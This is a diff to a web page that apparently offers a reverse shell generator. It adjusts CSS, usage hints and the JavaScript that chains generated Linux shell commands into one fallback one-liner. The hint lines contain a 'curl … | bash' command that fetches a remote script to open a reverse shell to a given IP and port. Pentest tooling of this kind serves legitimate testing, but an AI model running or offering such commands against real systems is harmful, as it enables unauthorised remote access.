@@ -24,7 +24,7 @@ draft: false
     .rs-container .shell-box {background: #1e1e1e; padding: 20px; border-radius: 8px; margin-bottom: 20px; border: 1px solid #444;}
     .rs-container .shell-output {background: #0a0a0a; border: 1px solid #333; padding: 15px; border-radius: 4px; font-family: "Courier New", monospace; color: #00ff00; word-break: break-all; line-height: 1.5; max-height: 200px; overflow-y: auto; font-size: 12px;}
     .rs-container .no-params {background: #2a2a2a; padding: 20px; border-radius: 8px; border: 1px solid #555; color: #aaa; text-align: center;}
-    .rs-container code {background: #2a2a2a; padding: 2px 6px; border-radius: 3px; font-family: monospace; color: #88ff88;}
+    .rs-container code {background: #2a2a2a; padding: 2px 6px; border-radius: 3px; font-family: monospace; color: #88ff88; word-break: break-all;}
     .rs-container p {color: #aaa; margin-bottom: 10px;}
     .rs-container .info {color: #888; font-size: 0.9em; margin-top: 10px;}
 </style>
@@ -52,8 +52,8 @@ draft: false
 </div>
 <button onclick="generateShells()" style="margin-top: 25px;">Generate</button>
 </div>
-<p class="info">💡 Or use URL: <code>?ip:port</code> (e.g., <code>?192.168.1.100:4444</code>)</p>
-<p class="info">⚡ Or directly: <code>curl -sL axolol.fr/r|bash -s 192.168.1.100</code> <span style="color:#666">(<code>:port</code> optional, default 4444)</span></p>
+<p class="info">💡 Or use URL: <code>https://www.axolol.fr/rs/?192.168.1.100:4444</code></p>
+<p class="info">⚡ Or directly: <code>curl -sL axolol.fr/r|bash -s 192.168.1.100:4444</code></p>
 </div>
 <div id="shells-container" style="display: none;">
 <div id="shells-output"></div>
@@ -129,7 +129,7 @@ draft: false
             .filter(shell => (shell.meta || []).includes('linux') && shell.raw !== false)
             .map(shell => shell.command.replace(/{ip}/g, ip).replace(/{port}/g, port));
         if (linuxCmds.length) {
-            const liarsLast = (a, b) => (/^php -r |use Socket/.test(b) ? 1 : 0) - (/^php -r |use Socket/.test(a) ? 1 : 0);
+            const liarsLast = (a, b) => (/php -r |use Socket/.test(a) ? 1 : 0) - (/php -r |use Socket/.test(b) ? 1 : 0);
             const oneLiner = '(' + [...linuxCmds].sort(liarsLast).join(') || (') + ')';
             const oneLinerBox = document.createElement('div');
             oneLinerBox.className = 'shell-box';
